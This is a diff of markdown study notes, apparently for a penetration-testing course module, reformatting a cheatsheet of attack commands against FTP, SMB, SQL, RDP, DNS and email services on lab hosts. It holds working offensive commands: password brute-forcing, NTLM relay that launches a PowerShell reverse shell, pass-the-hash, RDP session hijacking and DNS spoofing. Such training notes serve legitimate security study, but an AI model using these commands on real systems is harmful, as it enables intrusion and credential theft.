@@ -37,8 +37,9 @@ MX records identify the responsible mail server(s): may point to self-hosted inf
 ## Tools & Commands
 Official module cheatsheet + section commands, reproduced for exam reference:
 
-```
 ### Attacking FTP
+
+```
 ftp 192.168.2.142                                                   # connect with the ftp client
 nc -v 192.168.2.142 21                                              # connect with netcat
 hydra -l user1 -P /usr/share/wordlists/rockyou.txt ftp://192.168.2.142    # brute force FTP
@@ -47,8 +48,11 @@ medusa -u fiona -P /usr/share/wordlists/rockyou.txt -h 10.129.203.7 -M ftp   # b
 nmap -Pn -v -n -p80 -b anonymous:password@10.10.110.213 172.17.0.2  # FTP Bounce scan (-b)
 # CoreFTP CVE-2022-22836 directory traversal / arbitrary file write:
 curl -k -X PUT -H "Host: <IP>" --basic -u <user>:<pass> --data-binary "PoC." --path-as-is https://<IP>/../../../../../../whoops
+```
 
 ### Attacking SMB
+
+```
 sudo nmap 10.129.14.128 -sV -sC -p139,445                           # version/OS fingerprint via Samba banner
 smbclient -N -L //10.129.14.128                                     # null-session share listing
 smbmap -H 10.129.14.128                                             # enumerate shares + permissions
@@ -67,8 +71,11 @@ sudo responder -I <iface>                                            # capture N
 hashcat -m 5600 hash.txt /usr/share/wordlists/rockyou.txt            # crack captured NetNTLMv2
 impacket-ntlmrelayx --no-http-server -smb2support -t 10.10.110.146   # relay captured NTLM auth, dump SAM
 impacket-ntlmrelayx --no-http-server -smb2support -t 192.168.220.146 -c 'powershell -e <base64-cmd>'   # relay + execute a PowerShell reverse shell
+```
 
 ### Attacking SQL Databases (MySQL / MSSQL)
+
+```
 nmap -Pn -sV -sC -p1433 10.10.10.125                                 # MSSQL version/hostname enumeration
 mysql -u julio -pPassword123 -h 10.129.20.13                        # connect to MySQL
 sqlcmd -S SRVMSSQL\SQLEXPRESS -U julio -P 'MyPassword!' -y 30 -Y 30  # connect to MSSQL (Windows, sqlcmd)
@@ -96,8 +103,11 @@ sqlcmd> EXECUTE AS LOGIN = 'sa'                                        # imperso
 sqlcmd> REVERT                                                         # revert impersonation
 sqlcmd> SELECT srvname, isremote FROM sysservers                       # identify linked servers (1=remote,0=linked)
 sqlcmd> EXECUTE('select @@servername, @@version, system_user, is_srvrolemember(''sysadmin'')') AT [LINKED_SERVER]   # pivot query to a linked server
+```
 
 ### Attacking RDP
+
+```
 nmap -Pn -p3389 192.168.2.143                                         # confirm RDP (ms-wbt-server)
 crowbar -b rdp -s 192.168.220.142/32 -U users.txt -c 'password123'    # RDP password spray
 hydra -L usernames.txt -p 'password123' 192.168.2.143 rdp              # RDP password spray/brute force
@@ -107,8 +117,11 @@ sc.exe create sessionhijack binpath= "cmd.exe /k tscon 2 /dest:rdp-tcp#13"   # c
 net start sessionhijack                                                # execute the RDP session-hijack service (not on Server 2019)
 reg add HKLM\System\CurrentControlSet\Control\Lsa /t REG_DWORD /v DisableRestrictedAdmin /d 0x0 /f   # enable Restricted Admin Mode
 xfreerdp /v:192.168.2.141 /u:admin /pth:A9FDFA038C4B75EBC76DC855DD74F0DA   # Pass-the-Hash RDP login
+```
 
 ### Attacking DNS
+
+```
 nmap -p53 -Pn -sV -sC 10.10.110.213                                    # DNS version/banner
 dig AXFR @ns1.inlanefreight.htb inlanefreight.htb                      # attempt a zone transfer
 fierce --domain zonetransfer.me                                        # enumerate NS + attempt zone transfer
@@ -116,8 +129,11 @@ subfinder -d inlanefreight.com -v                                      # subdoma
 ./subbrute.py inlanefreight.com -s ./names.txt -r ./resolvers.txt      # offline/internal subdomain brute force (custom resolvers)
 host support.inlanefreight.com                                         # resolve CNAME -> check for dangling/takeover-able target
 # DNS spoofing: edit /etc/ettercap/etter.dns with "target.com A <attacker-ip>", then enable the dns_spoof plugin in Ettercap after ARP-poisoning both targets
+```
 
 ### Attacking Email Services
+
+```
 host -t MX microsoft.com                                               # find mail servers
 dig mx inlanefreight.com | grep "MX" | grep -v ";"
 host -t A mail1.inlanefreight.htb.                                     # resolve a mail subdomain's A record
